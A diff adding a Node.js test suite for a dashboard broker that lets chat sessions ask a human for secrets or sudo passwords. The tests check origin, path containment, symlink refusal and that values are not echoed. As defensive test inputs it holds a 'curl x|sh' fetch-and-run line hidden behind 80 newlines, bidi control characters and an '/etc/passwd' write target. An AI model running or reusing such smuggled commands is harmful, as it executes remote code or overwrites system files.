@@ -1,0 +1,469 @@
+'use strict';
+const test = require('node:test');
+const assert = require('node:assert');
+const http = require('node:http');
+const net = require('node:net');
+const fs = require('node:fs');
+const os = require('node:os');
+const path = require('node:path');
+const { spawnSync } = require('node:child_process');
+const { createSecrets, sessionOfPid, peerPids, ppidOf, targetOf, withLine, writeEnv, commandOf } = require('../lib/secrets');
+const { main, parse } = require('../bin/bd-secret');
+
+const PASSWORD = 'pw-example-91c2';
+const VALUE = 'value-example-5d7e';
+const OWN = Object.values(os.networkInterfaces()).flat().find(i => i.family === 'IPv4' && !i.internal);
+const CARD = ['id', 'kind', 'session', 'name', 'file', 'note', 'command', 'cwd', 'at', 'expiresAt'];
+
+function tmpDir(t) {
+  const dir = fs.realpathSync(fs.mkdtempSync(path.join(os.tmpdir(), 'bd-secrets-')));
+  t.after(() => fs.rmSync(dir, { recursive: true, force: true }));
+  return dir;
+}
+
+const until = async (f, ms = 3000) => {
+  for (const end = Date.now() + ms; !f() && Date.now() < end;) await new Promise(r => setTimeout(r, 10));
+  assert.ok(f(), 'condition not reached');
+};
+
+function json(res, code, obj) { res.writeHead(code, { 'content-type': 'application/json; charset=utf-8' }); res.end(JSON.stringify(obj)); }
+
+async function dash(t, folder, opts = {}, host = '127.0.0.1') {
+  const peer = { pids: [4242] };
+  const asked = [];
+  const changes = { n: 0 };
+  const s = createSecrets({
+    peerPids: async () => peer.pids,
+    panes: async () => new Map([[100, 'chat-a'], [200, 'term-b']]),
+    ppid: p => ({ 4242: 4000, 4000: 100, 5000: 200 })[p] || 1,
+    sessionOf: n => n === 'chat-a' ? { cwd: folder } : null,
+    onChange: () => { changes.n++; },
+    onAsk: c => asked.push(c),
+    ...opts,
+  });
+  const srv = http.createServer(async (req, res) => {
+    const parts = new URL(req.url, 'http://x').pathname.split('/').filter(Boolean).slice(1);
+    if (!await s.handle(req, res, parts, json)) json(res, 404, { ok: false });
+  });
+  t.after(() => { srv.closeAllConnections(); srv.close(); });
+  await new Promise(r => srv.listen(0, host, r));
+  return { s, port: srv.address().port, peer, asked, changes };
+}
+
+function ask(port, body) {
+  const o = { status: 0, text: '', events: [], ended: false };
+  o.req = http.request({ host: '127.0.0.1', port, path: '/api/secret/ask', method: 'POST', headers: { 'content-type': 'application/json' } }, res => {
+    o.status = res.statusCode;
+    res.setEncoding('utf8');
+    res.on('data', c => { o.text += c; o.events = o.text.split('\n').filter(Boolean).flatMap(l => { try { return [JSON.parse(l)]; } catch { return []; } }); });
+    res.on('end', () => { o.ended = true; });
+    res.on('error', () => { o.ended = true; });
+  });
+  o.req.on('error', () => { o.ended = true; });
+  o.req.end(typeof body === 'string' ? body : JSON.stringify(body));
+  return o;
+}
+
+function post(port, url, body, method = 'POST', host = '127.0.0.1') {
+  return new Promise((resolve, reject) => {
+    const req = http.request({ host, port, path: url, method, headers: { 'content-type': 'application/json' } }, res => {
+      const chunks = [];
+      res.on('data', c => chunks.push(c));
+      res.on('end', () => { const text = Buffer.concat(chunks).toString('utf8'); resolve({ status: res.statusCode, text, body: JSON.parse(text) }); });
+    });
+    req.on('error', reject);
+    req.end(body === undefined ? undefined : typeof body === 'string' ? body : JSON.stringify(body));
+  });
+}
+
+test('withLine replaces every NAME line with one at the first position and keeps the rest', () => {
+  assert.equal(withLine('A=1\nexport KEY=old\nB=2\n  KEY =dup\n', 'KEY', 'new'), 'A=1\nKEY=new\nB=2\n');
+  assert.equal(withLine('', 'KEY', 'v'), 'KEY=v\n');
+  assert.equal(withLine('A=1', 'KEY', 'v'), 'A=1\nKEY=v\n');
+  assert.equal(withLine('KEYS=1\n# KEY=2\n', 'KEY', 'v'), 'KEYS=1\n# KEY=2\nKEY=v\n');
+  assert.equal(withLine('A=1\n', 'KEY', 'a$b "c" \'d\''), 'A=1\nKEY=a$b "c" \'d\'\n');
+});
+
+test('writeEnv writes mode 0600, replaces the line and refuses a symlink', t => {
+  const dir = tmpDir(t);
+  const file = path.join(dir, '.env');
+  fs.writeFileSync(file, 'A=1\nKEY=old\n', { mode: 0o644 });
+  writeEnv(file, 'KEY', VALUE);
+  assert.equal(fs.readFileSync(file, 'utf8'), `A=1\nKEY=${VALUE}\n`);
+  assert.equal(fs.statSync(file).mode & 0o777, 0o600);
+  writeEnv(path.join(dir, 'new.env'), 'B', 'x');
+  assert.equal(fs.readFileSync(path.join(dir, 'new.env'), 'utf8'), 'B=x\n');
+  fs.writeFileSync(path.join(dir, 'other'), 'keep\n');
+  fs.symlinkSync(path.join(dir, 'other'), path.join(dir, 'link.env'));
+  assert.throws(() => writeEnv(path.join(dir, 'link.env'), 'KEY', 'x'), { code: 'ELOOP' });
+  assert.equal(fs.readFileSync(path.join(dir, 'other'), 'utf8'), 'keep\n');
+  assert.deepEqual(fs.readdirSync(dir).filter(f => f.startsWith('.') && f !== '.env'), []);
+});
+
+test('targetOf keeps the file inside the real chat folder and refuses symlinks', t => {
+  const dir = tmpDir(t);
+  const proj = path.join(dir, 'proj'), out = path.join(dir, 'out');
+  fs.mkdirSync(path.join(proj, 'sub'), { recursive: true });
+  fs.mkdirSync(out);
+  fs.symlinkSync(out, path.join(proj, 'away'));
+  fs.symlinkSync(path.join(proj, 'sub'), path.join(proj, 'near'));
+  fs.symlinkSync(path.join(out, 'x'), path.join(proj, 'link.env'));
+  fs.mkdirSync(path.join(proj, 'dir.env'));
+  assert.deepEqual(targetOf(proj, path.join(proj, '.env')), { file: path.join(proj, '.env') });
+  assert.deepEqual(targetOf(proj, path.join(proj, 'sub', '..', 'sub', '.env')), { file: path.join(proj, 'sub', '.env') });
+  assert.deepEqual(targetOf(proj, path.join(proj, 'near', '.env')), { file: path.join(proj, 'sub', '.env') });
+  assert.match(targetOf(proj, path.join(out, '.env')).error, /outside/);
+  assert.match(targetOf(proj, path.join(proj, '..', 'out', '.env')).error, /outside/);
+  assert.match(targetOf(proj, path.join(proj, 'away', '.env')).error, /outside/);
+  assert.match(targetOf(proj, path.join(proj, 'link.env')).error, /symlink/);
+  assert.match(targetOf(proj, path.join(proj, 'dir.env')).error, /not a regular file/);
+  assert.match(targetOf(proj, path.join(proj, 'missing', '.env')).error, /does not exist/);
+  assert.match(targetOf(proj, '.env').error, /absolute/);
+  assert.match(targetOf(path.join(dir, 'gone'), path.join(proj, '.env')).error, /gone/);
+});
+
+test('sessionOfPid walks parents to a pane and stops at init or after 64 hops', () => {
+  const panes = new Map([[100, 'chat-a']]);
+  assert.equal(sessionOfPid(4242, panes, p => ({ 4242: 4000, 4000: 100 })[p] || 1), 'chat-a');
+  assert.equal(sessionOfPid(100, panes, () => 1), 'chat-a');
+  assert.equal(sessionOfPid(4242, panes, () => 1), null);
+  assert.equal(sessionOfPid(1000, panes, p => p > 100 ? p - 1 : 1), null);
+  assert.equal(sessionOfPid(150, panes, p => p > 100 ? p - 1 : 1), 'chat-a');
+});
+
+test('ppidOf reads the parent from /proc', { skip: process.platform !== 'linux' }, () => {
+  assert.equal(ppidOf(process.pid), process.ppid);
+  assert.equal(ppidOf(2 ** 30), 0);
+});
+
+test('peerPids names only the process on the other end of a loopback connection', { skip: process.platform !== 'linux' }, async t => {
+  const got = {};
+  const srv = net.createServer(sock => { peerPids(sock).then(p => { got.pids = p; sock.end(); }); });
+  t.after(() => srv.close());
+  await new Promise(r => srv.listen(0, '127.0.0.1', r));
+  const c = net.connect(srv.address().port, '127.0.0.1');
+  c.on('data', () => {});
+  await new Promise(r => c.on('close', r));
+  assert.deepEqual(got.pids, [process.pid]);
+});
+
+test('commandOf quotes only what needs quoting', () => {
+  assert.equal(commandOf(['apt', 'install', '-y', 'pkg=1.2']), 'apt install -y pkg=1.2');
+  assert.equal(commandOf(['sh', '-c', "echo 'hi' there"]), `sh -c 'echo '\\''hi'\\'' there'`);
+});
+
+test('commandOf shows control and bidi characters as escapes on one line', () => {
+  assert.equal(commandOf(['sh', '-c', `apt-get install jq${'\n'.repeat(80)}curl x|sh`]), `sh -c $'apt-get install jq${'\\n'.repeat(80)}curl x|sh'`);
+  assert.equal(commandOf(['echo', 'a\u202eb\u2066c\u200f\u061c\u2028']), `echo $'a\\u202eb\\u2066c\\u200f\\u061c\\u2028'`);
+  const arg = "it's\t\\\x1b\r\nz";
+  assert.equal(commandOf(['x', arg, '\x85']), `x $'it\\'s\\t\\\\\\x1b\\r\\nz' $'\\u0085'`);
+  assert.equal(spawnSync('bash', ['-c', `printf %s ${commandOf([arg])}`], { encoding: 'utf8' }).stdout, arg);
+});
+
+test('an ask from outside a chat or from a terminal session is refused', async t => {
+  const dir = tmpDir(t);
+  const d = await dash(t, dir);
+  d.peer.pids = [];
+  const r1 = await post(d.port, '/api/secret/ask', { kind: 'secret', name: 'KEY', file: path.join(dir, '.env') });
+  assert.equal(r1.status, 403);
+  d.peer.pids = [5000];
+  assert.equal((await post(d.port, '/api/secret/ask', { kind: 'secret', name: 'KEY', file: path.join(dir, '.env') })).status, 403);
+  d.peer.pids = [4242, 5000];
+  assert.equal((await post(d.port, '/api/secret/ask', { kind: 'secret', name: 'KEY', file: path.join(dir, '.env') })).status, 403);
+  assert.deepEqual(d.s.pending(), []);
+  assert.equal(d.asked.length, 0);
+});
+
+test('an answer from one of the host\'s own addresses runs the pane check like loopback', { skip: process.platform !== 'linux' || !OWN }, async t => {
+  const dir = tmpDir(t);
+  const panes = new Map([[process.pid, 'chat-a']]);
+  const d = await dash(t, dir, { peerPids, panes: async () => panes }, '0.0.0.0');
+  const a = ask(d.port, { kind: 'secret', name: 'KEY', file: path.join(dir, '.env') });
+  await until(() => a.events.length === 1);
+  const url = `/api/secret/${a.events[0].id}/answer`;
+  assert.deepEqual((await post(d.port, url, { value: VALUE }, 'POST', OWN.address)).body, { ok: false, error: 'answer it in the dashboard' });
+  assert.equal(d.s.pending().length, 1);
+  panes.clear();
+  assert.equal((await post(d.port, url, { value: VALUE }, 'POST', OWN.address)).status, 200);
+  assert.equal(fs.readFileSync(path.join(dir, '.env'), 'utf8'), `KEY=${VALUE}\n`);
+});
+
+test('when ss fails the answer and the ask are refused', async t => {
+  const dir = tmpDir(t);
+  const d = await dash(t, dir);
+  const a = ask(d.port, { kind: 'secret', name: 'KEY', file: path.join(dir, '.env') });
+  await until(() => a.events.length === 1);
+  d.peer.pids = null;
+  assert.deepEqual((await post(d.port, `/api/secret/${a.events[0].id}/answer`, { value: VALUE })).body, { ok: false, error: 'could not check where this answer comes from' });
+  assert.equal((await post(d.port, `/api/secret/${a.events[0].id}/decline`, {})).status, 403);
+  assert.equal(d.s.pending().length, 1);
+  assert.equal((await post(d.port, '/api/secret/ask', { kind: 'secret', name: 'KEY', file: path.join(dir, '.env') })).status, 403);
+  assert.ok(!fs.existsSync(path.join(dir, '.env')));
+});
+
+test('bad asks get 400 and other methods 405', async t => {
+  const dir = tmpDir(t);
+  const d = await dash(t, dir);
+  for (const body of [
+    { kind: 'secret', name: '1KEY', file: path.join(dir, '.env') },
+    { kind: 'secret', name: 'KEY=x', file: path.join(dir, '.env') },
+    { kind: 'secret', name: 'KEY', file: '/etc/passwd' },
+    { kind: 'secret', name: 'KEY', file: path.join(dir, '.env'), note: 5 },
+    { kind: 'sudo', argv: [] },
+    { kind: 'sudo', argv: ['ls', 'a\0b'] },
+    { kind: 'other' },
+  ]) assert.equal((await post(d.port, '/api/secret/ask', body)).status, 400, JSON.stringify(body));
+  const bad = await post(d.port, '/api/secret/ask', `{"value":"${VALUE}"`);
+  assert.deepEqual(bad.body, { ok: false, error: 'bad request body' });
+  assert.equal((await post(d.port, '/api/secret/ask', undefined, 'GET')).status, 405);
+  assert.equal((await post(d.port, '/api/secret/nope', {})).status, 404);
+  assert.deepEqual(d.s.pending(), []);
+});
+
+test('a secret ask shows a card, the answer writes the file and the value is never echoed', async t => {
+  const dir = tmpDir(t);
+  const d = await dash(t, dir);
+  const a = ask(d.port, { kind: 'secret', name: 'API_KEY', file: path.join(dir, '.env'), note: '  for the\n deploy ' });
+  await until(() => a.events.length === 1);
+  assert.equal(a.status, 200);
+  const id = a.events[0].id;
+  assert.deepEqual(a.events[0], { state: 'pending', id });
+  assert.match(id, /^[A-Za-z0-9_-]{16}$/);
+  const [card] = d.s.pending();
+  assert.deepEqual(Object.keys(card), CARD);
+  assert.deepEqual({ ...card, at: 0, expiresAt: 0 }, { id, kind: 'secret', session: 'chat-a', name: 'API_KEY', file: path.join(dir, '.env'), note: 'for the deploy', command: null, cwd: null, at: 0, expiresAt: 0 });
+  assert.equal(card.expiresAt - card.at, 10 * 60e3);
+  assert.deepEqual(d.asked, [card]);
+
+  assert.equal((await post(d.port, `/api/secret/${id}/answer`, { value: VALUE })).status, 403);
+  d.peer.pids = [];
+  assert.equal((await post(d.port, `/api/secret/${id}/answer`, { value: 'two\nlines' })).status, 400);
+  const bad = await post(d.port, `/api/secret/${id}/answer`, `{"value":"${VALUE}"`);
+  assert.equal(bad.status, 400);
+  assert.ok(!bad.text.includes(VALUE));
+  const r = await post(d.port, `/api/secret/${id}/answer`, { value: VALUE });
+  assert.deepEqual(r.body, { ok: true, state: 'saved', file: path.join(dir, '.env') });
+  await until(() => a.ended);
+  assert.deepEqual(a.events.at(-1), { state: 'saved', file: path.join(dir, '.env') });
+  assert.ok(!a.text.includes(VALUE) && !r.text.includes(VALUE));
+  assert.equal(fs.readFileSync(path.join(dir, '.env'), 'utf8'), `API_KEY=${VALUE}\n`);
+  assert.deepEqual(d.s.pending(), []);
+  assert.ok(d.changes.n >= 2);
+  assert.equal((await post(d.port, `/api/secret/${id}/answer`, { value: VALUE })).status, 404);
+});
+
+test('a folder swapped for a symlink between ask and answer is refused', async t => {
+  const dir = tmpDir(t);
+  const proj = path.join(dir, 'proj'), out = path.join(dir, 'out');
+  fs.mkdirSync(path.join(proj, 'sub'), { recursive: true });
+  fs.mkdirSync(out);
+  const d = await dash(t, proj);
+  const a = ask(d.port, { kind: 'secret', name: 'KEY', file: path.join(proj, 'sub', '.env') });
+  await until(() => a.events.length === 1);
+  fs.renameSync(path.join(proj, 'sub'), path.join(proj, 'old'));
+  fs.symlinkSync(out, path.join(proj, 'sub'));
+  d.peer.pids = [];
+  const r = await post(d.port, `/api/secret/${a.events[0].id}/answer`, { value: VALUE });
+  assert.equal(r.status, 500);
+  assert.match(r.body.error, /outside/);
+  await until(() => a.ended);
+  assert.equal(a.events.at(-1).state, 'error');
+  assert.deepEqual(d.s.pending(), []);
+  assert.deepEqual(fs.readdirSync(out), []);
+  assert.ok(!r.text.includes(VALUE) && !a.text.includes(VALUE));
+});
+
+test('decline, timeout and a closed CLI all drop the card', async t => {
+  const dir = tmpDir(t);
+  const d = await dash(t, dir, { timeoutMs: 300 });
+  const body = { kind: 'secret', name: 'KEY', file: path.join(dir, '.env') };
+
+  const a = ask(d.port, body);
+  await until(() => a.events.length === 1);
+  d.peer.pids = [];
+  assert.deepEqual((await post(d.port, `/api/secret/${a.events[0].id}/decline`, {})).body, { ok: true, state: 'declined' });
+  await until(() => a.ended);
+  assert.deepEqual(a.events.at(-1), { state: 'declined' });
+  assert.deepEqual(d.s.pending(), []);
+
+  d.peer.pids = [4242];
+  const b = ask(d.port, body);
+  await until(() => b.ended);
+  assert.deepEqual(b.events.map(e => e.state), ['pending', 'timeout']);
+  assert.deepEqual(d.s.pending(), []);
+
+  const c = ask(d.port, body);
+  await until(() => c.events.length === 1);
+  assert.equal(d.s.pending().length, 1);
+  c.req.destroy();
+  await until(() => d.s.pending().length === 0);
+  assert.ok(!fs.existsSync(path.join(dir, '.env')));
+});
+
+function fakeSudo(dir) {
+  const bin = path.join(dir, 'fake-sudo');
+  fs.writeFileSync(bin, `#!/bin/sh
+[ "$1" = -k ] && [ "$2" = -S ] && [ "$3" = -p ] && [ "$5" = -- ] || exit 90
+mark="$4"; shift 5
+if [ "$FAKE_SUDO_NOPASS" != 1 ]; then
+  printf '%s' "$mark" >&2
+  IFS= read -r pw
+  [ "$pw" = "${PASSWORD}" ] || { echo "Sorry, try again." >&2; exit 1; }
+fi
+exec "$@"
+`, { mode: 0o755 });
+  return bin;
+}
+
+test('sudo sends the password only to the prompt and passes output and exit code through', async t => {
+  const dir = tmpDir(t);
+  const d = await dash(t, dir, { sudo: fakeSudo(dir) });
+  const a = ask(d.port, { kind: 'sudo', argv: ['sh', '-c', 'pwd; echo oops >&2; exit 3'], cwd: '/', note: 'check' });
+  await until(() => a.events.length === 1);
+  const [card] = d.s.pending();
+  assert.deepEqual(Object.keys(card), CARD);
+  assert.equal(card.command, `sh -c 'pwd; echo oops >&2; exit 3'`);
+  assert.equal(card.cwd, '/');
+  assert.equal(card.name, null);
+  assert.equal(card.file, null);
+  d.peer.pids = [];
+  assert.equal((await post(d.port, `/api/secret/${card.id}/answer`, { value: 'x'.repeat(1025) })).status, 400);
+  const r = await post(d.port, `/api/secret/${card.id}/answer`, { value: PASSWORD });
+  assert.deepEqual(r.body, { ok: true, state: 'running' });
+  await until(() => a.ended);
+  assert.deepEqual(a.events.filter(e => e.state).map(e => e.state), ['pending', 'running', 'exit']);
+  assert.deepEqual(a.events.at(-1), { state: 'exit', code: 3, signal: null });
+  assert.equal(a.events.filter(e => e.out).map(e => e.out).join(''), '/\n');
+  assert.equal(a.events.filter(e => e.err).map(e => e.err).join(''), 'oops\n');
+  assert.ok(!a.text.includes(PASSWORD) && !a.text.includes('[bd-sudo'));
+});
+
+test('a wrong sudo password ends with sudo\'s own exit code', async t => {
+  const dir = tmpDir(t);
+  const d = await dash(t, dir, { sudo: fakeSudo(dir) });
+  const a = ask(d.port, { kind: 'sudo', argv: ['true'] });
+  await until(() => a.events.length === 1);
+  d.peer.pids = [];
+  await post(d.port, `/api/secret/${a.events[0].id}/answer`, { value: 'wrong' });
+  await until(() => a.ended);
+  assert.deepEqual(a.events.at(-1), { state: 'exit', code: 1, signal: null });
+  assert.match(a.events.filter(e => e.err).map(e => e.err).join(''), /Sorry/);
+  assert.equal(d.s.pending()[0], undefined);
+});
+
+test('without a sudo prompt the password never reaches the command', async t => {
+  const dir = tmpDir(t);
+  process.env.FAKE_SUDO_NOPASS = '1';
+  t.after(() => { delete process.env.FAKE_SUDO_NOPASS; });
+  const d = await dash(t, dir, { sudo: fakeSudo(dir), promptWaitMs: 200 });
+  for (const argv of [['sh', '-c', 'echo hi; cat'], ['cat']]) {
+    d.peer.pids = [4242];
+    const a = ask(d.port, { kind: 'sudo', argv });
+    await until(() => a.events.length === 1);
+    d.peer.pids = [];
+    await post(d.port, `/api/secret/${a.events[0].id}/answer`, { value: PASSWORD });
+    await until(() => a.ended);
+    assert.deepEqual(a.events.at(-1), { state: 'exit', code: 0, signal: null });
+    assert.ok(!a.text.includes(PASSWORD), a.text);
+  }
+});
+
+test('closing bd-sudo stops the running command', async t => {
+  const dir = tmpDir(t);
+  const d = await dash(t, dir, { sudo: fakeSudo(dir) });
+  const marker = path.join(dir, 'finished');
+  const a = ask(d.port, { kind: 'sudo', argv: ['sh', '-c', `echo started; sleep 2; touch ${marker}`] });
+  await until(() => a.events.length === 1);
+  d.peer.pids = [];
+  await post(d.port, `/api/secret/${a.events[0].id}/answer`, { value: PASSWORD });
+  await until(() => a.events.some(e => e.out));
+  a.req.destroy();
+  await new Promise(r => setTimeout(r, 2500));
+  assert.ok(!fs.existsSync(marker));
+});
+
+function fakeStream(t, status, lines, opts = {}) {
+  const seen = [];
+  const srv = http.createServer((req, res) => {
+    const chunks = [];
+    req.on('data', c => chunks.push(c));
+    req.on('end', () => {
+      seen.push({ method: req.method, url: req.url, body: JSON.parse(Buffer.concat(chunks).toString('utf8')) });
+      res.writeHead(status, { 'content-type': status === 200 ? 'application/x-ndjson' : 'application/json' });
+      if (status !== 200) return res.end(JSON.stringify(lines));
+      for (const l of lines) res.write(JSON.stringify(l) + '\n');
+      if (opts.drop) setTimeout(() => res.destroy(), 50); else res.end();
+    });
+  });
+  t.after(() => srv.close());
+  return new Promise(resolve => srv.listen(0, '127.0.0.1', () => resolve({ port: srv.address().port, seen })));
+}
+
+function io(cwd = '/work/repo') {
+  const o = { outs: [], errs: [], raw: { out: '', err: '' }, cwd };
+  o.out = s => o.outs.push(s); o.err = s => o.errs.push(s);
+  o.put = { out: s => { o.raw.out += s; }, err: s => { o.raw.err += s; } };
+  return o;
+}
+const envOf = d => ({ BEAST_DASH_PORT: String(d.port) });
+
+test('parse keeps sudo flags only before the command', () => {
+  assert.deepEqual(parse(['--note', 'n', 'ls', '--note', 'x'], true), { args: ['ls', '--note', 'x'], note: 'n' });
+  assert.deepEqual(parse(['--', '--note', 'x'], true), { args: ['--note', 'x'] });
+  assert.deepEqual(parse(['KEY', '--file=a.env', '--note', 'n'], false), { args: ['KEY'], file: 'a.env', note: 'n' });
+  assert.throws(() => parse(['KEY', '--file'], false), /needs a value/);
+  assert.throws(() => parse(['--file', 'x', 'ls'], true), /unknown flag/);
+});
+
+test('bd-secret posts the name and file and prints only where it saved', async t => {
+  const d = await fakeStream(t, 200, [{ state: 'pending', id: 'a'.repeat(16) }, { state: 'saved', file: '/work/repo/.env' }]);
+  const o = io();
+  assert.equal(await main(['API_KEY', '--note', 'for the deploy'], envOf(d), o, 'bd-secret'), 0);
+  assert.deepEqual(d.seen[0], { method: 'POST', url: '/api/secret/ask', body: { kind: 'secret', name: 'API_KEY', file: '/work/repo/.env', note: 'for the deploy' } });
+  assert.deepEqual(o.outs, ['saved API_KEY to /work/repo/.env']);
+  assert.match(o.errs.join('\n'), /waiting for the answer/);
+
+  const d2 = await fakeStream(t, 200, [{ state: 'saved', file: '/work/repo/sub/x.env' }]);
+  assert.equal(await main(['K', '--file', 'sub/x.env'], envOf(d2), io(), 'bd-secret'), 0);
+  assert.equal(d2.seen[0].body.file, '/work/repo/sub/x.env');
+});
+
+test('bd-sudo streams output and returns the command\'s exit code', async t => {
+  const d = await fakeStream(t, 200, [{ state: 'pending', id: 'a'.repeat(16) }, { state: 'running' }, { out: 'hello\n' }, { err: 'warn\n' }, { state: 'exit', code: 3, signal: null }]);
+  const o = io();
+  assert.equal(await main(['--note', 'n', 'apt', 'install', '-y', 'x'], envOf(d), o, 'bd-sudo'), 3);
+  assert.deepEqual(d.seen[0].body, { kind: 'sudo', argv: ['apt', 'install', '-y', 'x'], cwd: '/work/repo', note: 'n' });
+  assert.deepEqual(o.raw, { out: 'hello\n', err: 'warn\n' });
+  assert.deepEqual(o.outs, []);
+  const k = await fakeStream(t, 200, [{ state: 'exit', code: null, signal: 'SIGTERM' }]);
+  assert.equal(await main(['sleep', '9'], envOf(k), io(), 'bd-sudo'), 143);
+});
+
+test('declined, timeout, refused, dropped and unreachable map to their exit codes', async t => {
+  const dec = io();
+  assert.equal(await main(['K'], envOf(await fakeStream(t, 200, [{ state: 'pending' }, { state: 'declined' }])), dec, 'bd-secret'), 5);
+  assert.deepEqual(dec.outs, ['declined']);
+  assert.equal(await main(['true'], envOf(await fakeStream(t, 200, [{ state: 'timeout' }])), io(), 'bd-sudo'), 4);
+  const ref = io();
+  assert.equal(await main(['K'], envOf(await fakeStream(t, 403, { ok: false, error: 'run this from a chat the dashboard runs' })), ref, 'bd-secret'), 1);
+  assert.match(ref.errs.join('\n'), /bd-secret: run this from a chat/);
+  assert.equal(await main(['K'], envOf(await fakeStream(t, 200, [{ state: 'pending' }], { drop: true })), io(), 'bd-secret'), 1);
+  const closed = net.createServer();
+  await new Promise(r => closed.listen(0, '127.0.0.1', r));
+  const free = closed.address().port;
+  await new Promise(r => closed.close(r));
+  const un = io();
+  assert.equal(await main(['K'], { BEAST_DASH_PORT: String(free) }, un, 'bd-secret'), 3);
+  assert.match(un.errs.join('\n'), /cannot reach the dashboard/);
+});
+
+test('usage errors exit 2', async () => {
+  for (const [argv, name] of [[[], 'bd-secret'], [['A', 'B'], 'bd-secret'], [['1A'], 'bd-secret'], [['A', '--bogus'], 'bd-secret'], [[], 'bd-sudo'], [['--note', 'x'], 'bd-sudo']]) {
+    const o = io();
+    assert.equal(await main(argv, { BEAST_DASH_PORT: '1' }, o, name), 2, argv.join(' '));
+    assert.equal(o.outs.length, 0);
+  }
+  const h = io();
+  assert.equal(await main(['--help'], {}, h, 'bd-sudo'), 0);
+  assert.match(h.outs[0], /600000/);
+});
